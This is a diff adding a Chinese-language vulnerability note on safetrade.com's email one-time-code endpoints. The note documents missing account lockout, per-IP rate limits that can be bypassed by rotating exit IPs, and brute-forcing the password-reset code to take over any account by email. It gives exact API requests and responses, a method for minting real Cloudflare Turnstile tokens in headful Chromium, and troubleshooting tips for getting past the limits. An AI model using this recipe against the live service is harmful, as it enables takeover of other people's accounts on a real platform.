@@ -1,0 +1,54 @@
+# safe.trade 邮箱 OTP 校验：无账户级锁定，仅 IP 级限速
+
+## 前置
+- 目标可直连：`curl --noproxy '*'`（走记录代理会落 Cloudflare 挑战/改写响应）
+- 一个固定邮箱（可用不存在的地址）+ 任意 6 位错误码
+- 无需 Turnstile token、无需登录态
+
+## 1) 单发确认：接口直接进入校验，不要求 captcha
+POST https://safetrade.com/api/v2/auth/identity/users/confirm_code
+Content-Type: application/json
+
+{"email":"<固定邮箱>","email_code":"000000"}
+
+→ 422 {"errors":["identity.code.code_invalid"]}
+
+## 2) 无账户级锁定（核心判据）
+- 2s 间隔连发 22 次 → 22/22 422 identity.code.code_invalid，无任何 429
+- 同一邮箱累计 110+ 次错误 6 位码 → 从未出现账户锁定/冻结类错误
+
+## 3) 唯一防线：约 20 次/60s/出口 IP
+- 1s 间隔连发 30 次 → 前 20 次 422 identity.code.code_invalid，第 21 次起 429 {"errors":["request.limit_exceeded"]}
+- 换出口 IP（经代理/换节点）→ 新 IP 桶立即干净，无全局/账户级封禁
+- 结论：暴破速率 ≈ 20 次/分钟/IP，随可用 IP 数线性放大
+
+## 4) 限速键取真实 TCP 源 IP（头不可伪造）
+- `X-Forwarded-For: 1.2.3.4` / `X-Real-IP: 9.9.9.9` / `Forwarded: for=6.6.6.6` → 全部仍 429
+- `CF-Connecting-IP` → Cloudflare 403 error code 1000
+
+## 5) 密码重置确认同桶
+POST /api/v2/auth/identity/users/password/confirm_code
+Content-Type: application/json
+
+{"email":"<target>","email_code":"000000","password":"Zz9!qqqq","confirm_password":"Zz9!qqqq"}
+
+→ 422 {"errors":["identity.code.code_invalid"]}
+错误码正确时才进入“设置新密码”；无 captcha、无锁定；global 限速期间同样 429（共享同一 IP 桶）。
+即：一旦猜中 6 位码，可直接改写该邮箱账户密码。
+
+## Turnstile 侧（注册/登录需要，本条一并记录）
+- 注册/登录接口强制 Turnstile，sitekey 公开：`0x4AAAAAAFTatxk6W5sqDW6V`
+- 可用 headful Chromium 在目标页面上下文自建 widget：
+  `turnstile.render(div,{sitekey:'0x4AAAAAAFTatxk6W5sqDW6V',appearance:'always'})`
+  再点击复选框，约 10–20s 得到约 730 字符真 token
+- 注册：POST /api/v2/auth/identity/users {"email","password","captcha_response":"<token>"} → 201 pending
+- 邮箱确认：POST /api/v2/auth/identity/users/confirm_code → 201 active
+- 登录：POST /api/v2/auth/identity/sessions（同 email/password + 新 token）→ 200 + `Set-Cookie: safetrade_id=...`
+- token 强度：同一 token 二次使用 → 422 identity.captcha.invalid；先打 password/generate_code 后同 token 打 sessions → 422；生成后约 16 分钟失效（72s/174s 时仍接受）；无 action 绑定
+- 对照：bogus token → 422 identity.captcha.invalid（服务端确实执行 siteverify）
+
+## 失败时的常见原因
+- 429：单 IP 超过约 20 次/60s，换 IP 或等窗口
+- 403 CF 挑战/Just a moment：没加 --noproxy '*' 或出口 IP 被 CF 判为风险
+- 422 code_invalid：码错误（本漏洞就是允许持续猜）
+- 注册 422 captcha.invalid：token 复用/过期/非同一 page context 生成
